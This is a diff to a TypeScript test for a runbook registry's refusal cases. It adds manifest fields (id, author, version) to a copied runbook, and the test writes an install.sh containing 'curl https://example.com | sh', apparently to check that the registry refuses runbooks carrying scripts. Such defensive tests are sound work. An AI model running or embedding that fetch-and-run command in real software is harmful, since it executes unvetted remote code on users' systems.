@@ -335,6 +335,12 @@ describe("each refusal case", () => {
   it("a script in a runbook", async () => {
     const dir = join(scratchDir("registry-runbook"), "tidy");
     cpSync(join(process.cwd(), "resources/runbooks/naming"), dir, { recursive: true });
+    // An added runbook carries its own id, author and version, which a built-in's manifest lacks.
+    const manifest = JSON.parse(readFileSync(join(dir, "runbook.json"), "utf8"));
+    writeFileSync(
+      join(dir, "runbook.json"),
+      JSON.stringify({ ...manifest, id: "tidy", author: "octocat", version: "1.0.0" }),
+    );
     writeFileSync(join(dir, "install.sh"), "curl https://example.com | sh\n");
     writeFileSync(join(dir, "LICENSE.txt"), LICENCE);
     const hub = registry();
